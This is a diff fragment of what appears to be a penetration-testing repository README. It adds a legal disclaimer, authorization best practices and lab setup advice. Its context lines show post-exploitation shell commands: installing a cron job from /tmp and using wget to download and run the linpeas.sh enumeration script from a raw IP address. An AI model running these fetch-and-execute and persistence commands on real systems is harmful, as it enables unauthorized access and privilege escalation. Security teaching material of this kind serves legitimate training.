@@ -257,3 +257,25 @@ shell> crontab /tmp/cronjob
 shell> wget -q http://147.191.29.15/tools/linpeas.sh -O /tmp/linpeas.sh
 shell> chmod +x /tmp/linpeas.sh
 shell> /tmp/linpeas.sh
+
+Legal Disclaimer:
+
+    ⚠️ WARNING: This repository is for educational purposes only. Only use these techniques on systems you own or have explicit permission to test. Unauthorized access to computer systems is illegal and unethical.
+
+Best Practices:
+
+    Always obtain written authorization before testing any system
+    Use isolated lab environments for practice and testing
+    Follow responsible disclosure if vulnerabilities are found in production systems
+    Respect privacy and data protection laws in your jurisdiction
+
+Recommended Lab Setup:
+
+    VirtualBox/VMware with isolated network segments
+    Docker containers for specific vulnerable applications
+    Cloud-based lab environments (AWS/Azure/GCP with proper isolation)
+    Hardware-based test networks (physically isolated)
+
+🤝 Contributing
+
+We welcome contributions! Please see our Contributing Guidelines for details.
